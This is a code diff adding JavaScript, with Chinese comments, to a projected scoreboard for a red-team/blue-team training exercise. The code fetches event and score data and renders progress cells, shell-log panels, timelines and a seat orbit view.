+  // 抓 /red-seats 給軌道畫紅隊環用——跟 /blue-seats 對稱，抓不到就當
+  // 沒有紅隊席位，不影響其他面板。
+  // issue #101：軌道球數原本用 /blue-seats（只看 Metis 有沒有建出這個
+  // 容器），沒人領走的座位也會出現一顆球，那個位置永遠不會被打。改成
+  // 「這個座位真的有人連過」——查 /events?team=blue 有沒有出現連線起訖
+  // 橫幅（isConnectionBanner，跟藍隊時間軸過濾用同一支函式），有就代表
+  // 至少 blue-a 或 blue-b 其中一台真的被開過。這個訊號不依賴報名網站/
+  // admission 的「已認領」狀態（那是 /roster 的 container 欄位，只有接
+  // 了報名網站整合的部署才有意義）——純看連線行為，任何部署方式都適用，
+  // 不需要額外的 fallback 分支。
+  async function fetchActiveBlueSeatIds(apiBase) {
+    try {
+      var res = await fetch(apiBase + "/events?team=blue&limit=5000");
+      if (!res.ok) throw new Error("HTTP " + res.status);
+      var events = await res.json();
+      var seen = {};
+      events.forEach(function (e) {
+        if (!isConnectionBanner(e.message)) return;
+        // 去掉 blue-[ab]- 字首只留座位編號——跟 distinctBlueSeatCount()
+        // 同一個理由：blue-a-01／blue-b-01 是同一個座位的外網/內網兩台
+        // 機器，任一台連過就算這個座位「有人用」，不是兩顆球。
+        var seatNo = String(e.source || "").replace(/^blue-[ab]-/, "");
+        if (seatNo) seen[seatNo] = true;
+      });
+      return Object.keys(seen).sort();
+    } catch (err) {
+      return [];
+    }
+  }
+
+  async function refreshBreachPanel(apiBase) {
+    var breaches = [];
+    var externalSize = 0;
+    var internalSize = 0;
+    var redSeatIds = [];
+    try {
+      var res = await fetch(apiBase + "/possible-breaches");
+      if (!res.ok) throw new Error("HTTP " + res.status);
+      breaches = await res.json();
+      var external = new Set();
+      var internal = new Set();
+      breaches.forEach(function (b) {
+        (b.layer === "internal" ? internal : external).add(b.target_host);
+      });
+      externalSize = external.size;
+      internalSize = internal.size;
+    } catch (err) {
+      breaches = [];
+      externalSize = 0;
+      internalSize = 0;
+    }
+    try {
+      var redRes = await fetch(apiBase + "/red-seats");
+      redSeatIds = redRes.ok ? await redRes.json() : [];
+    } catch (err) {
+      redSeatIds = [];
+    }
+    // 球體跟下面的外網/內網/總入侵次數數字列要用同一份座位清單，不然
+    // 球數（真的連過線的座位）跟分母（原本各自算一次）會對不上——issue
+    // #101 後續，使用者截圖抓到的落差。先算出真實座位數（realCount，
+    // 沒有保底），沒有真實資料時球體/分母才共用同一組保底佔位編號。
+    var realBlueSeatIds = await fetchActiveBlueSeatIds(apiBase);
+    var realCount = realBlueSeatIds.length;
+    var blueSeatIds = realBlueSeatIds;
+    if (blueSeatIds.length === 0) {
+      blueSeatIds = [];
+      for (var i = 1; i <= BREACH_GRID_FALLBACK; i++) blueSeatIds.push(String(i).padStart(2, "0"));
+    }
+    renderBreachPanel(externalSize, internalSize, breaches.length, realCount, blueSeatIds.length);
+    syncOrbit(breaches, blueSeatIds, redSeatIds);
+  }
+
+  // 藍隊整體修補進度：跟藍隊組長二次確認過——三個難度玩的是同一台靶機、
+  // 同樣 7 關（checker.py 的 vuln1-7，5 題公開 + 2 題隱藏加分題），
+  // checker 輸出一模一樣，難度不影響題目結構，固定 7 格，不分難度。
+  // 「稽核覆蓋率」那套（曾經以為困難模式是完全不同機制）已證實不是
+  // 目前的真實設計，整塊移除；難度下拉選單也拿掉了，不再有東西可切。
+  function average(nums) {
+    return nums.reduce(function (a, b) { return a + b; }, 0) / nums.length;
+  }
+
+  // 最近一次成功抓到的 /blue-scores 資料——難度切換功能已經拿掉了（固定
+  // 7 格，三個難度用同一台靶機、同一套 checker.py 題目，見上面
+  // renderBlueProgress 開頭的說明），這裡快取的真正理由是 setPanelState()
+  // 切換「對局中/無對局」顯示狀態時（updateBluePanelMode()）要重畫格子，
+  // 不想為了這個切換多打一次 /blue-scores。
+  var lastBlueScores = [];
+  var lastBlueSeatCount = 0;
+  // /blue-seats 的原始容器名稱清單（不只是筆數）——renderBreachPanel 的
+  // distinctBlueSeatCount 要拿名稱才能去重出真正的座位數，見該處註解。
+  var lastBlueSeatNames = [];
+
+  // scores 是 /blue-scores 回傳的整批席位清單（每個席位一筆 {total_score,
+  // max_score, checks}）。這面板刻意設計成不用人操作，多席位時只顯示
+  // 「全隊平均」，不顯示個別席位、不能切換——大分數是所有席位 total_score
+  // 的平均，滿分是所有席位 max_score 的平均（部分席位解鎖隱藏題、部分還
+  // 沒解鎖時，各自 max_score 是 100 或 140，取平均才不會失真）。每一格
+  // 代表「這一關」，填色高度＝過這關的席位數／總席位數（見上面 CSS 的
+  // .cell-fill 註解）——是連續的完成比例，不是某一個席位的 pass/fail。
+  //
+  // totalSeats 是 /blue-seats 掃出來、真的存在的席位數（見 issue #22
+  // 後續討論）——跟 scores.length 分開算：scores 只有 checker.py 真的
+  // 有回報分數的席位（目前已知 auto_watch.sh 沒涵蓋 blue-b-*，那些席位
+  // 完全不會出現在 scores 裡），分母只用 scores.length 會比實際席位數
+  // 少。分母＝兩者取大，分子（passCounts、平均分數）維持只算有分數的
+  // 席位——沒分數的席位沒有「pass 或 fail」可言，硬算成 fail 或拉進
+  // 平均分數都是編造，只讓分母反映真實席位數就好。
+  function renderBlueProgress(scores, totalSeats) {
+    scores = scores || [];
+    totalSeats = totalSeats || 0;
+    lastBlueScores = scores;
+    lastBlueSeatCount = totalSeats;
+    var hasData = scores.length > 0;
+    var denom = Math.max(scores.length, totalSeats) || 1;
+    var checkCount = 7; // 5 題公開 + 2 題隱藏加分題，三個難度都一樣
+    var fallbackMax = 140;
+
+    var avgScore = hasData ? average(scores.map(function (s) { return s.total_score; })) : 0;
+    var avgMax = hasData ? average(scores.map(function (s) { return s.max_score; })) : fallbackMax;
+    document.getElementById("blue-score").textContent = hasData ? Math.round(avgScore) : "—";
+    document.getElementById("blue-score-max").textContent = Math.round(avgMax);
+    document.getElementById("blue-score-fill").style.width =
+      hasData ? Math.round((avgScore / avgMax) * 100) + "%" : "0%";
+
+    // 第 i 格的完成比例／計數＝checks[i] 存在且 pass 的席位數／denom
+    // （見上方 denom 說明）。
+    var passCounts = [];
+    for (var idx = 0; idx < checkCount; idx++) {
+      passCounts.push(scores.filter(function (s) { return s.checks[idx] && s.checks[idx].status === "pass"; }).length);
+    }
+
+    // 最後兩格（隱藏加分題）0 人完成時是虛線、不填色、不疊字；一旦有人
+    // 過就變成一般格子，但疊字只顯示完成人數，不顯示分母（跟前 5 格的
+    // "X/N" 不同——使用者明確要求的呈現方式，不是遺漏）。
+    var HIDDEN_INDICES = [5, 6];
+
+    var host = document.getElementById("blue-cells");
+    host.innerHTML = "";
+    // 上面放滿 3 格，其餘擠第二排——5 格是 3+2，7 格是 3+4，同一條規則。
+    var rowSizes = [Math.min(3, checkCount), checkCount - Math.min(3, checkCount)];
+    var i = 0;
+    rowSizes.forEach(function (size) {
+      var row = el("div", "cell-row");
+      for (var n = 0; n < size && i < checkCount; n++, i++) {
+        var count = passCounts[i];
+        var isHidden = HIDDEN_INDICES.indexOf(i) !== -1;
+
+        if (isHidden && count === 0) {
+          row.appendChild(el("div", "cell cell-locked"));
+          continue;
+        }
+
+        var cell = el("div", "cell");
+        var fill = el("div", "cell-fill");
+        var ratio = hasData ? count / denom : 0;
+        fill.style.height = Math.round(ratio * 100) + "%";
+        // 使用者要求比照沙漏視覺化那組水波技巧，加在填色的頂端——兩層
+        // 同一個波形 SVG 各自捲動，跨在填色頂端做出「這是液體」的動態
+        // 邊界，取代原本死板的水平色塊邊界。wave 是 fill 的子元素，
+        // fill 本身用 height% + transition 控制填色高度，wave 自然跟著
+        // fill 的頂端一起動，不用另外寫 JS 算位置。
+        // 滿格（ratio>=1）不加水波——填滿之後上面已經沒有空間可以顯示
+        // 液面邊界，硬加只會讓波浪貼著格子頂端被裁掉一截，看起來像殘影，
+        // 使用者確認滿格就正常實心填滿就好。
+        if (ratio < 1) {
+          var wave = el("div", "cell-wave");
+          wave.innerHTML =
+            '<svg class="cell-wave-svg cell-wave-back" viewBox="0 0 2400 60" preserveAspectRatio="none">' +
+            '<path d="M0 30 Q150 10 300 30 T600 30 T900 30 T1200 30 V60 H0 Z"></path>' +
+            '<path d="M1200 30 Q1350 10 1500 30 T1800 30 T2100 30 T2400 30 V60 H1200 Z"></path>' +
+            '</svg>' +
+            '<svg class="cell-wave-svg cell-wave-front" viewBox="0 0 2400 60" preserveAspectRatio="none">' +
+            '<path d="M0 32 Q150 48 300 32 T600 32 T900 32 T1200 32 V60 H0 Z"></path>' +
+            '<path d="M1200 32 Q1350 48 1500 32 T1800 32 T2100 32 T2400 32 V60 H1200 Z"></path>' +
+            '</svg>';
+          fill.appendChild(wave);
+        }
+        cell.appendChild(fill);
+        // 沒資料時不疊字（跟填色一樣維持空白，不編造 0/0）。
+        if (hasData) {
+          var countEl = el("div", "cell-count");
+          countEl.textContent = isHidden ? String(count) : count + "/" + denom;
+          cell.appendChild(countEl);
+        }
+        row.appendChild(cell);
+      }
+      host.appendChild(row);
+    });
+  }
+
+  // 全隊平均，前端算——/blue-scores 回傳的是「每個席位」清單，聚合成
+  // 單一數字才符合「面板不用人操作、只看得到全隊」的要求（見上）。
+  // /blue-seats 是額外的席位數來源（見 renderBlueProgress 的 totalSeats
+  // 說明），失敗就當 0，不影響分數本身。都抓不到就退回無資料狀態，
+  // 不編造分數。
+  async function refreshBlueProgress(apiBase) {
+    var scores = [];
+    try {
+      var res = await fetch(apiBase + "/blue-scores");
+      if (!res.ok) throw new Error("HTTP " + res.status);
+      scores = await res.json();
+    } catch (err) {
+      scores = [];
+    }
+    var totalSeats = 0;
+    try {
+      var seatRes = await fetch(apiBase + "/blue-seats");
+      if (!seatRes.ok) throw new Error("HTTP " + seatRes.status);
+      var seats = await seatRes.json();
+      // /blue-seats 是「容器」清單（blue-a-01／blue-b-01 各一筆，同一個
+      // 座位的外網/內網兩台機器）——直接拿 seats.length 當座位分母會把
+      // 每個座位算兩次，跟 renderBreachPanel() 同一個坑，用同一支
+      // distinctBlueSeatCount() 去重才是真正的座位數。
+      totalSeats = distinctBlueSeatCount(seats);
+      lastBlueSeatNames = seats;
+    } catch (err) {
+      totalSeats = 0; // 抓不到就退回只用 scores.length 當分母，不影響分數本身
+      lastBlueSeatNames = [];
+    }
+    renderBlueProgress(scores, totalSeats);
+  }
+
+  // 沒有真實座位可用時 Shell 面板的預設裝飾字串（純視覺，跟真實席位
+  // 名稱無關）；有真資料時一律用下面的 redPromptFor()/bluePromptFor()
+  // 解析出真正的座位標籤。
+  var RED_PROMPT = "r01$";
+  // 藍隊裝飾字串用 "a01/b01$"，不是單一座位——這個常數同時給閃爍游標
+  // （沒有對應到特定事件，見 renderIdleBlueShell()／refreshBlueShell()
+  // 尾端）跟 bluePromptFor() 解析失敗時的退回值用，藍隊 Shell 面板本來
+  // 就同時混著外網（blue-a）／內網（blue-b）兩種來源，寫死單一個 b01$
+  // 會讓人誤以為游標只代表其中一邊。
+  var BLUE_PROMPT = "a01/b01$";
+
+  // 藍隊 Shell 原本不分來源、全部用同一句 BLUE_PROMPT，外網（blue-a）／
+  // 內網（blue-b）兩台完全不同的機器在畫面上長得一模一樣，看不出這行
+  // 指令是哪一台打的。source 欄位本來就是 seat log 檔名（如
+  // "blue-a-01"，跟 distinctBlueSeatCount() 解析的是同一份命名慣例），
+  // 拆出 a／b＋座位編號組回 "a01$"／"b01$"，沿用上面短格式的裝飾風格
+  // （不是恢復成舊的 "blue@host:~$" 長格式），跟外網/內網攻擊拓樸格的
+  // 分法對上。解析不出來（非預期格式）才退回 BLUE_PROMPT，不讓整行
+  // 顯示壞掉。
+  function bluePromptFor(source) {
+    var m = /^blue-([ab])-(.+)$/.exec(String(source || ""));
+    return m ? m[1] + m[2] + "$" : BLUE_PROMPT;
+  }
+
+  // 紅隊版本，同一套解析慣例——"red-01" 拆成 "r01$"。多隊演練時光看
+  // 時間軸的動作類型分不出來是哪一席發動/修補的（見 issue #62），這個
+  // 標籤加在時間軸每一列最後面用來標出來源，不只是 Shell 面板專用。
+  function redPromptFor(source) {
+    var m = /^red-(.+)$/.exec(String(source || ""));
+    return m ? "r" + m[1] + "$" : RED_PROMPT;
+  }
+
+  // Shell 面板該顯示幾行不寫死常數——量測 .shell-body 實際能放下多少行
+  // （用 CSS 算出來的 padding/line-height/gap 反推），面板高度以後因版面
+  // 調整跟著變，這裡不用手動跟著猜一個新數字。.stage 現在是 CSS 100%
+  // 撐滿視窗（不是固定 1920×1080＋transform 縮放），resize 會真的改變
+  // .shell-body 的實際渲染尺寸——但這支只在每次 refresh() 輪詢時被呼叫
+  // （見下面兩處呼叫處），resize 後最多等一個 POLL_MS 週期就會用新尺寸
+  // 重算，不用額外綁 resize 事件。
+  // 這支算的是「假設每筆歷史紀錄只佔一行」時塞得下幾筆——長指令現在會
+  // 換行到最多兩行（見 .shell-body .text 的 line-clamp），實際佔用高度
+  // 可能比這裡算出來的多。刻意不改成保守估計（假設每筆都是兩行）：那樣
+  // 平常大多數指令只有一行時，畫面會空出一大截沒用到，投影可讀性反而
+  // 變差。多算出來的部分靠 .shell-body 的 overflow:hidden 兜底裁掉，
+  // 換來的代價是最舊那幾筆偶爾會被從中間裁掉一半，不是常見情況（多數
+  // 指令沒那麼長），接受這個取捨。
+  function shellCapacity(hostId) {
+    var host = document.getElementById(hostId);
+    var style = getComputedStyle(host);
+    var padding = parseFloat(style.paddingTop) + parseFloat(style.paddingBottom);
+    var gap = parseFloat(style.rowGap) || 0;
+    var lineHeight = parseFloat(style.lineHeight); // getComputedStyle 已解析成 px
+    var usable = host.clientHeight - padding;
+    var slot = lineHeight + gap;
+    // 扣一行給游標本身——游標每次都會多畫一行，不能佔掉一格歷史紀錄的空間。
+    var lines = Math.floor((usable + gap) / slot) - 1;
+    return Math.max(1, lines);
+  }
+
+  // 用 textContent 組行，不是塞 innerHTML 字串——指令內容是紅隊在終端機
+  // 打的原始文字，未經任何清洗，直接串進 HTML 字串會有 XSS 風險（這頁是
+  // 投影給全場看的公開頁面，沒有登入態可偷，但畫面被亂改一樣是問題）。
+  function shellLine(promptColor, promptText, timeText, bodyText, bodyEl) {
+    var line = el("div", "line");
+    if (timeText) {
+      var t = document.createElement("span");
+      t.className = "time";
+      t.textContent = timeText;
+      line.appendChild(t);
+    }
+    var p = document.createElement("span");
+    p.style.color = promptColor;
+    p.textContent = promptText;
+    line.appendChild(p);
+    if (bodyEl) {
+      line.appendChild(bodyEl);
+    } else {
+      var body = document.createElement("span");
+      body.className = "text";
+      body.textContent = bodyText;
+      line.appendChild(body);
+    }
+    return line;
+  }
+
+  // Shell 面板的原始訊息裡，script 這支錄影工具自己會印出連線開始/結束
+  // 的橫幅（"Script started on ...[COMMAND=...]"／"Script done on
+  // ...[COMMAND_EXIT_CODE=...]"），不是使用者打的指令，塞在清單裡很吵。
+  // 時間已經有獨立的 timeText 欄位顯示，這裡只把訊息本身換成精簡通知，
+  // 不重複印一次時間戳。抓不到符合的格式就照原樣顯示，不吃掉真的內容。
+  // 連線起訖橫幅判斷——跟上面 formatShellMessage() 認的是同一組格式（一個
+  // 判斷「是不是」、一個負責「轉成什麼字樣」）。紅隊時間軸這層過濾在後端
+  // evaluate_outcomes()／is_connection_banner() 就做掉了，藍隊時間軸完全
+  // 是前端組的（buildBlueTimeline() 直接吃 /events 原始資料），沒有對應
+  // 的後端過濾，這裡補齊。Blue Shell 面板刻意不濾——那裡本來就是要看逐行
+  // 原始連線紀錄的地方，只有時間軸這種「摘要」視圖才需要拿掉。
+  function isConnectionBanner(raw) {
+    return !!raw && (/^Script started on /.test(raw) || /^Script done on /.test(raw));
+  }
+
+  function formatShellMessage(raw) {
+    if (!raw) return raw;
+    if (/^Script started on /.test(raw)) return "已開始新連線";
+    var doneMatch = /^Script done on .*COMMAND_EXIT_CODE="(\d+)"/.exec(raw);
+    if (doneMatch) return "連線結束（exit " + doneMatch[1] + "）";
+    return raw;
+  }
+
+  function caretEl(color) {
+    var c = document.createElement("span");
+    c.className = "caret";
+    c.style.background = color;
+    return c;
+  }
+
+  // 藍隊 Shell 的初始靜止狀態——畫面剛載入、第一次 /events 還沒回來前用這個
+  // 占位，跟紅隊那邊 728 行的用法一樣。舊註解說「cmdlog 刻意不轉送藍隊」已
+  // 經過期：seat_log_receiver.py（issue #16）上線後 blue-{a,b}-*.cmd 也會
+  // 被 tail 進 normalized_events，見下面 refreshBlueShell()。
+  // .shell-body 現在可以捲動（見 CSS 端註解），host.innerHTML="" 之後
+  // scrollTop 會重置回頂端——每次重繪完都要捲到底部，不然畫面會卡在
+  // 最舊的那幾筆，看不到最新指令跟游標本身。
+  function scrollShellToBottom(host) {
+    host.scrollTop = host.scrollHeight;
+  }
+
+  function renderIdleBlueShell() {
+    var blueHost = document.getElementById("blue-shell");
+    blueHost.innerHTML = "";
+    blueHost.appendChild(shellLine("#62b0ff", BLUE_PROMPT, null, null, caretEl("#62b0ff")));
+    scrollShellToBottom(blueHost);
+  }
+
+  // 藍隊 Shell：真資料，跟 refreshRedShell 對稱——seat_log_receiver.py
+  // 把 blue-{a,b}-*.cmd 的內容正規化寫進 normalized_events 後，/events?
+  // team=blue 就查得到，不用等任何人先開新的資料源。抓不到就退回無資料
+  // 狀態，不編造內容。
+  async function refreshBlueShell(apiBase) {
+    try {
+      var res = await fetch(apiBase + "/events?team=blue&limit=5000");
+      if (!res.ok) throw new Error("HTTP " + res.status);
+      var events = await res.json();
+      // blue.remediation 是 blue_score_receiver.py 自己合成的事件（checker.py
+      // 驗證通過時補一筆，見該檔案說明），不是玩家在終端機打的指令——Blue
+      // Shell 是逐行終端機紀錄，混進這種合成訊息（"checker.py: ... 已修復"）
+      // 會讓人以為那也是一句指令。這則訊息真正該出現的地方是藍隊時間軸
+      // （見 buildBlueTimeline() 的「已修復」標籤），這裡直接濾掉。
+      events = events.filter(function (e) { return e.event_type !== "blue.remediation"; });
+      var recent = events.slice(-shellCapacity("blue-shell"));
+      var host = document.getElementById("blue-shell");
+      host.innerHTML = "";
+      recent.forEach(function (e) {
+        host.appendChild(shellLine("#62b0ff", bluePromptFor(e.source), fmtTime(e.observed_at), formatShellMessage(e.message) || e.event_type || ""));
+      });
+      // 游標那行沒有對應到特定事件，沿用固定 prompt。
+      host.appendChild(shellLine("#62b0ff", BLUE_PROMPT, null, null, caretEl("#62b0ff")));
+      scrollShellToBottom(host);
+    } catch (err) {
+      // 靜默失敗，理由同 refreshRedShell——連線狀態已經由主要的 /analysis
+      // 輪詢跟狀態列處理，這裡失敗不該讓整頁看起來掛掉。
+      renderIdleBlueShell();
+    }
+  }
+
+  // 紅隊 Shell：真資料——logship.sh 的 role=red 本來就會轉送每一席的
+  // cmdlog（見 syslog_receiver.py 的 red_payload_from_syslog），/events
+  // 直接查得到，不用等任何人先開新的資料源。抓不到就退回無資料狀態，
+  // 不編造內容。
+  async function refreshRedShell(apiBase) {
+    try {
+      // store.list_events()（issue #97 修好後）是 ORDER BY observed_at
+      // DESC LIMIT N 抓最新 N 筆、伺服器端 reverse 回正序——這裡抓
+      // limit=5000 整批回來後還是要在前端切尾巴，因為畫面能顯示的行數
+      // （shellCapacity）比 5000 小很多，不是要繞過「抓到最舊資料」的
+      // 舊限制（跟 /analysis?limit=5000 同一種做法）。
+      var res = await fetch(apiBase + "/events?team=red&limit=5000");
+      if (!res.ok) throw new Error("HTTP " + res.status);
+      var events = await res.json();
+      var recent = events.slice(-shellCapacity("red-shell"));
+      var host = document.getElementById("red-shell");
+      host.innerHTML = "";
+      recent.forEach(function (e) {
+        host.appendChild(shellLine("#ff6b78", redPromptFor(e.source), fmtTime(e.observed_at), formatShellMessage(e.message) || e.event_type || ""));
+      });
+      // 游標那行沒有對應到特定事件，沿用固定 prompt（跟 refreshBlueShell() 同慣例）。
+      host.appendChild(shellLine("#ff6b78", RED_PROMPT, null, null, caretEl("#ff6b78")));
+      scrollShellToBottom(host);
+    } catch (err) {
+      // 靜默失敗——連線狀態已經由主要的 /analysis 輪詢跟狀態列處理，這裡
+      // 失敗不該讓整頁看起來掛掉，退回單純游標。
+      var host = document.getElementById("red-shell");
+      host.innerHTML = "";
+      host.appendChild(shellLine("#ff6b78", RED_PROMPT, null, null, caretEl("#ff6b78")));
+      scrollShellToBottom(host);
+    }
+  }
+
+  // 左右兩塊面板（紅／藍隊進度）沒有真實資料模型，能不能顯示只看
+  // 「目前有沒有對局在跑」（hasMatch，來自 /analysis 的 red_actions）——
+  // 有對局才顯示示意用的靜止進度條，沒有就直接講清楚「目前無對局中」，
+  // 不要讓觀眾誤以為空白的清單是資料還沒載入。
+  var lastHasMatch = false;
+
+  function updateBluePanelMode() {
+    document.getElementById("blue-patch").hidden = !lastHasMatch;
+    renderBlueProgress(lastBlueScores, lastBlueSeatCount);
+  }
+
+  function setPanelState(hasMatch) {
+    lastHasMatch = hasMatch;
+    // 「載入中」只是第一次成功拿到 /analysis 回應之前的過渡狀態——這支
+    // 函式只會在 refresh() 成功拿到資料後才被呼叫，所以在這裡關掉就
+    // 保證只會關一次、關了不會再開，不用另外開一個 flag 追蹤「是不是
+    // 第一次載入」。
+    document.getElementById("red-loading").hidden = true;
+    document.getElementById("blue-loading").hidden = true;
+    document.getElementById("red-empty").hidden = hasMatch;
+    document.getElementById("red-breach").hidden = !hasMatch;
+    document.getElementById("blue-empty").hidden = hasMatch;
+    updateBluePanelMode();
+  }
+
+  function setStatus(state, text) {
+    statusDot.className = state || "";
+    statusDot.title = text;
+  }
+
+  async function refresh() {
+    try {
+      // issue #81：/analysis 全面公開即時，不再分 caller/延遲揭露。回傳
+      // 的是逐筆紅隊行動的成功/失敗/未知判定（outcomes），不是紅藍配對。
+      var res = await fetch(apiBase + "/analysis?limit=5000");
+      if (!res.ok) throw new Error("HTTP " + res.status);
+      var data = await res.json();
+
+      errorBanner.hidden = true;
+      setStatus("ok", "已連線 · " + apiBase);
+
+      var outcomes = data.outcomes || [];
+      var hasData = (data.red_actions || 0) > 0;
+      emptyBanner.hidden = hasData;
+      setPanelState(hasData);
+
+      // issue #83：頂列統計改成用跟時間軸同一份「過濾後」資料自己算，
+      // 不能直接信任後端 data.successes/failures/unknown——那是未過濾
+      // 的原始筆數，包含被 isNoiseMessage/collapseBurstsBySource 濾掉的
+      // 雜訊/殘缺片段，會比時間軸實際顯示的筆數多，畫面上兩邊對不起來
+      // （使用者截圖抓到的真 bug）。
+      var filteredOutcomes = filterRedOutcomes(outcomes);
+      var successCount = 0, failedCount = 0, unknownCount = 0;
+      filteredOutcomes.forEach(function (o) {
+        if (o.status === "success") successCount++;
+        else if (o.status === "failed") failedCount++;
+        else unknownCount++;
+      });
+      var rateDenom = successCount + failedCount;
+      document.getElementById("stat-success").textContent = hasData ? successCount : "—";
+      document.getElementById("stat-failed").textContent = hasData ? failedCount : "—";
+      document.getElementById("stat-unknown").textContent = hasData ? unknownCount : "—";
+      document.getElementById("stat-success-rate").textContent =
+        rateDenom === 0 ? "—" : Math.round((successCount / rateDenom) * 100) + "%";
+
+      lastOutcomes = filteredOutcomes; // 明細卡片（metricList）用同一份過濾後資料
+
+      // 座位標籤要查 rosterByContainer，先 await 讓查表更新完，才不會用到
+      // 上一輪的舊快取（這頁的一貫教訓）。
+      await refreshRoster(apiBase);
+      renderRedTimeline(buildRedTimeline(filteredOutcomes));
+
+      // 藍隊時間軸獨立打 /events，不跟紅隊配對——理由見 issue #81 的
+      // 大改（紅藍完全獨立行動）。跟 refreshBlueShell 各自獨立 fetch，
+      // 一個是給投影看板用的精簡時間軸、一個是完整逐行 Shell 紀錄，
+      // 用途不同，資料新鮮度各自輪詢，不共用同一次 fetch 結果。
+      try {
+        var blueRes = await fetch(apiBase + "/events?team=blue&limit=5000");
+        var blueEvents = blueRes.ok ? await blueRes.json() : [];
+        var blueTimeline = buildBlueTimeline(blueEvents);
+        renderBlueTimeline(blueTimeline);
+        // issue #95：頂列「藍隊已修復」格跟明細卡片用同一份 remediation 列，
+        // 不重新拉一次資料——跟 lastOutcomes／filteredOutcomes 同一種
+        // 「時間軸顯示幾筆、頂列數字就是幾筆」一致性原則。
+        lastBlueRemediations = blueTimeline.filter(function (item) { return item.remediation; });
+        // 這格是藍隊自己的修補進度，跟 hasData（紅隊有沒有行動）無關——
+        // 就算紅隊還沒開始打，藍隊也可能已經自己修好幾項，直接顯示真實
+        // 筆數（含 0），不套用其他三格「沒有紅隊資料就顯示 —」那條規則。
+        document.getElementById("stat-blue-fixed").textContent = lastBlueRemediations.length;
+      } catch (err) {
+        renderBlueTimeline([]);
+        lastBlueRemediations = [];
+        document.getElementById("stat-blue-fixed").textContent = "—";
+      }
+
+      // issue #95：移到紅隊/藍隊兩份資料都更新完之後才重繪明細卡片——
+      // 開著的卡片不管是紅隊三格還是「藍隊已修復」，都要吃到這一輪最新
+      // 資料，不能在 lastBlueRemediations 更新前就重繪（會顯示上一輪的
+      // 舊清單）。
+      refreshOpenTilePopup();
+
+      refreshRedShell(apiBase); // 獨立的 fetch，失敗不影響上面主要流程
+      refreshBlueShell(apiBase); // 同上
+      // issue #101 後續：refreshBreachPanel 現在用 fetchActiveBlueSeatIds()
+      // 自己獨立打 /events，不再讀 refreshBlueProgress 快取的
+      // lastBlueScores/lastBlueSeatNames——這裡維持 await 順序純粹是沿用
+      // 既有慣例，不是硬性依賴。
+      await refreshBlueProgress(apiBase);
+      refreshBreachPanel(apiBase);
+    } catch (err) {
+      setStatus("err", "連線失敗");
+      errorBanner.hidden = false;
+      errorBanner.textContent = "抓不到 " + apiBase + "/analysis：" + err.message + "（確認 API 位址、CORS）";
+    }
+  }
+
+  // .stage-wrap／.stage 現在是純 CSS 100% 撐滿 body 分配的可用空間（見
+  // CSS 端註解），不用 JS 算縮放比例、不用監聽 resize——瀏覽器自己處理。
+  // ?kiosk 網址參數：投影用，body padding 歸零，讓 .stage-wrap 撐滿整個
+  // 視窗，純 CSS class 切換，不需要額外的 JS 邏輯。
+  if (new URLSearchParams(location.search).has("kiosk")) {
+    document.body.classList.add("kiosk");
+  }
+
+  renderBreachPanel(0, 0, 0, 0, 0);
+  renderBlueProgress([], 0);
+  renderRedTimeline([]);
+  renderBlueTimeline([]);
+  renderIdleBlueShell();
+  document.getElementById("red-shell").appendChild(shellLine("#ff6b78", RED_PROMPT, null, null, caretEl("#ff6b78")));
+  // 「更新於」改成獨立即時時鐘（issue #29 item 4）：不綁 /analysis 輪詢
+  // 週期（原本 8 秒才動一次，看起來像卡住），改成每秒自己 tick，單純顯示
+  // 目前時刻，跟後面資料有沒有抓到新東西無關。
+  function tickClock() {
+    document.getElementById("stat-updated").textContent = new Date().toLocaleTimeString("zh-TW", { hour12: false });
+  }
+  tickClock();
+  setInterval(tickClock, 1000);
+
+  // 分頁切走再切回來，軌道球有時候會扁掉：瀏覽器對隱藏分頁凍結/回收
+  // CSS 動畫合成層的時機不保證父子兩層一致，靠「同名同時長、方向相反」
+  // 互相抵銷的動畫（.sphere/.blue-node-face、.ring-spin/.red-node-face）
+  // 相位對不上就會看起來扁掉。修法：分頁重新可見時全部強制歸零重播一次
+  // （設 animation:none 逼一次 reflow 再拿掉），保證父子動畫從同一刻
+  // 重新起跑，不管切走前發生什麼都能修正回來。
+  function resyncOrbitAnimations() {
+    var els = document.querySelectorAll(".sphere, .blue-node-face, .ring-spin, .red-node-face");
+    els.forEach(function (el) { el.style.animation = "none"; });
+    void document.body.offsetHeight;
+    els.forEach(function (el) { el.style.animation = ""; });
+  }
+  document.addEventListener("visibilitychange", function () {
+    if (document.visibilityState === "visible") resyncOrbitAnimations();
+  });
+
+  refresh();
+  setInterval(refresh, POLL_MS);
+})();
+</script>
+</body>
+</html>
